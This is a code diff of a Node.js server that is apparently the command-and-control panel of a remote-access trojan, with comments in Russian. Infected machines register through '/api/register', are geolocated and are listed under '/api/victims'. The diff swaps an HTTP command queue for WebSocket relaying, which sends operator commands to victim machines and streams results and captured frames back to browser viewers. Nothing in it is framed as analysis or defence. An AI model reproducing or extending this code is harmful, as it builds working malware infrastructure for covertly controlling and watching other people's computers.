@@ -9,13 +9,11 @@ const wss = new WebSocket.Server({ server });
 app.use(express.static(__dirname));
 app.use(express.json({ limit: '50mb' }));
 
-let clients = [];
-let commands = []; // очередь команд { hwid, cmd, payload, result, ts }
+let clients = []; // { hwid, pcName, ip, publicIp, os, country, countryCode, status, lastSeen, ws }
+let watchers = new Map(); // hwid -> Set<ws>
 
 async function lookupCountry(ip) {
-    if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') ||
-        ip.startsWith('192.168.') || ip.startsWith('10.') ||
-        ip.startsWith('172.')) {
+    if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') || ip.startsWith('192.168.') || ip.startsWith('10.') || ip.startsWith('172.')) {
         return { country: 'Local', code: '' };
     }
     try {
@@ -24,36 +22,28 @@ async function lookupCountry(ip) {
         const j = await r.json();
         if (j.success === false) return { country: 'N/A', code: '' };
         return { country: j.country || 'N/A', code: (j.country_code || '').toLowerCase() };
-    } catch {
-        return { country: 'N/A', code: '' };
-    }
+    } catch { return { country: 'N/A', code: '' }; }
 }
 
 app.post('/api/register', async (req, res) => {
     const b = req.body || {};
     const hwid = b.hwid || b.uid;
     if (!hwid) return res.status(400).json({ error: 'hwid required' });
-
-    const existing = clients.find(c => c.hwid === hwid);
-    if (existing) {
-        existing.pcName = b.pcName || existing.pcName;
-        existing.ip = b.ip || existing.ip;
-        existing.publicIp = b.publicIp || existing.publicIp;
-        existing.os = b.os || existing.os;
-        existing.lastSeen = Date.now();
-        existing.status = 'online';
+    let c = clients.find(x => x.hwid === hwid);
+    if (c) {
+        c.pcName = b.pcName || c.pcName;
+        c.ip = b.ip || c.ip;
+        c.publicIp = b.publicIp || c.publicIp;
+        c.os = b.os || c.os;
+        c.lastSeen = Date.now();
+        c.status = 'online';
     } else {
         const geo = await lookupCountry(b.publicIp || b.ip);
         clients.push({
-            hwid,
-            pcName: b.pcName || 'Unknown',
-            ip: b.ip || '0.0.0.0',
-            publicIp: b.publicIp || '',
-            os: b.os || 'N/A',
-            country: geo.country,
-            countryCode: geo.code,
-            status: 'online',
-            lastSeen: Date.now()
+            hwid, pcName: b.pcName || 'Unknown', ip: b.ip || '0.0.0.0',
+            publicIp: b.publicIp || '', os: b.os || 'N/A',
+            country: geo.country, countryCode: geo.code,
+            status: 'online', lastSeen: Date.now(), ws: null
         });
     }
     res.json({ ok: true });
@@ -61,88 +51,90 @@ app.post('/api/register', async (req, res) => {
 
 app.get('/api/victims', (req, res) => {
     res.json(clients.map(c => ({
-        hwid: c.hwid,
-        pcName: c.pcName,
-        ip: c.ip,
-        publicIp: c.publicIp,
-        os: c.os,
-        country: c.country,
-        countryCode: c.countryCode,
+        hwid: c.hwid, pcName: c.pcName, ip: c.ip, publicIp: c.publicIp,
+        os: c.os, country: c.country, countryCode: c.countryCode,
         status: c.status || 'online'
     })));
-});
-
-// Отправить команду клиенту
-app.post('/api/command', (req, res) => {
-    const { hwid, cmd, payload } = req.body || {};
-    if (!hwid || !cmd) return res.status(400).json({ error: 'hwid and cmd required' });
-    const c = clients.find(x => x.hwid === hwid);
-    if (!c) return res.status(404).json({ error: 'client not found' });
-
-    commands.push({ hwid, cmd, payload: payload || '', ts: Date.now() });
-    res.json({ ok: true });
-});
-
-// Получить результат команды
-app.get('/api/command/:hwid/:cmd', (req, res) => {
-    const { hwid, cmd } = req.params;
-    const result = commands.filter(c => c.hwid === hwid && c.cmd === cmd && c.result);
-    res.json(result.map(r => ({ cmd: r.cmd, result: r.result, ts: r.ts })));
-});
-
-// Клиент забирает очередь
-app.get('/api/poll/:hwid', (req, res) => {
-    const { hwid } = req.params;
-    const list = commands.filter(c => c.hwid === hwid && !c.result);
-    res.json(list.map(({ cmd, payload }) => ({ cmd, payload })));
-});
-
-// Клиент присылает результат
-app.post('/api/result', (req, res) => {
-    const { hwid, cmd, result } = req.body || {};
-    if (!hwid || !cmd) return res.status(400).json({ error: 'hwid and cmd required' });
-    const cmdObj = commands.find(c => c.hwid === hwid && c.cmd === cmd && !c.result);
-    if (cmdObj) cmdObj.result = result;
-    else commands.push({ hwid, cmd, result, ts: Date.now() });
-    res.json({ ok: true });
 });
 
 setInterval(() => {
     const now = Date.now();
     clients.forEach(c => {
-        if (now - (c.lastSeen || 0) > 60000) c.status = 'offline';
+        if (now - (c.lastSeen || 0) > 60000 && !c.ws) c.status = 'offline';
     });
 }, 10000);
 
+// WebSocket: отдельные роли — клиенты (C++) и зрители (браузер)
 wss.on('connection', (ws) => {
-    ws.on('message', (message) => {
-        try {
-            const data = JSON.parse(message);
-            if (data.type === 'register') {
-                const uid = data.uid || data.hwid;
-                const existing = clients.find(c => c.hwid === uid);
-                if (existing) {
-                    existing.socket = ws;
-                    existing.status = 'online';
-                    existing.lastSeen = Date.now();
-                } else {
-                    clients.push({
-                        hwid: uid,
-                        pcName: data.pcName || 'Unknown',
-                        ip: data.ip || '0.0.0.0',
-                        publicIp: '',
-                        os: data.os || 'N/A',
-                        country: 'N/A',
-                        countryCode: '',
-                        status: 'online',
-                        lastSeen: Date.now(),
-                        socket: ws
-                    });
-                }
+    ws.role = 'viewer';
+    ws.hwid = null;
+
+    ws.on('message', (data) => {
+        let msg;
+        try { msg = JSON.parse(data.toString()); } catch { return; }
+
+        if (msg.type === 'register') {
+            ws.role = 'client';
+            ws.hwid = msg.hwid || msg.uid;
+            const c = clients.find(x => x.hwid === ws.hwid);
+            if (c) { c.ws = ws; c.status = 'online'; c.lastSeen = Date.now(); }
+            ws.send(JSON.stringify({ type: 'registered', hwid: ws.hwid }));
+            return;
+        }
+
+        if (msg.type === 'watch') {
+            ws.role = 'viewer';
+            ws.hwid = msg.hwid;
+            if (!watchers.has(msg.hwid)) watchers.set(msg.hwid, new Set());
+            watchers.get(msg.hwid).add(ws);
+            return;
+        }
+
+        if (msg.type === 'unwatch') {
+            if (ws.hwid && watchers.has(ws.hwid)) {
+                watchers.get(ws.hwid).delete(ws);
             }
-        } catch (e) { console.error('WS parse error:', e); }
+            ws.hwid = null;
+            return;
+        }
+
+        // Команды от браузера к клиенту
+        if (ws.role === 'viewer' && msg.type === 'command') {
+            const c = clients.find(x => x.hwid === msg.hwid);
+            if (c && c.ws) c.ws.send(JSON.stringify({ type: 'command', id: msg.id, cmd: msg.cmd, payload: msg.payload }));
+            return;
+        }
+
+        // Результат от клиента
+        if (ws.role === 'client' && msg.type === 'result') {
+            const watchersSet = watchers.get(ws.hwid);
+            if (watchersSet) {
+                const out = JSON.stringify({ type: 'result', id: msg.id, cmd: msg.cmd, data: msg.data });
+                watchersSet.forEach(v => { if (v.readyState === 1) v.send(out); });
+            }
+            return;
+        }
+
+        // Бинарный кадр (base64 внутри JSON) от клиента
+        if (ws.role === 'client' && msg.type === 'frame') {
+            const watchersSet = watchers.get(ws.hwid);
+            if (watchersSet) {
+                const out = JSON.stringify({ type: 'frame', stream: msg.stream, data: msg.data });
+                watchersSet.forEach(v => { if (v.readyState === 1) v.send(out); });
+            }
+            return;
+        }
     });
-    ws.on('close', () => { clients = clients.filter(c => c.socket !== ws); });
+
+    ws.on('close', () => {
+        if (ws.role === 'client' && ws.hwid) {
+            const c = clients.find(x => x.hwid === ws.hwid);
+            if (c) c.ws = null;
+        }
+        if (ws.role === 'viewer' && ws.hwid && watchers.has(ws.hwid)) {
+            watchers.get(ws.hwid).delete(ws);
+        }
+    });
 });
 
 const PORT = process.env.PORT || 3000;
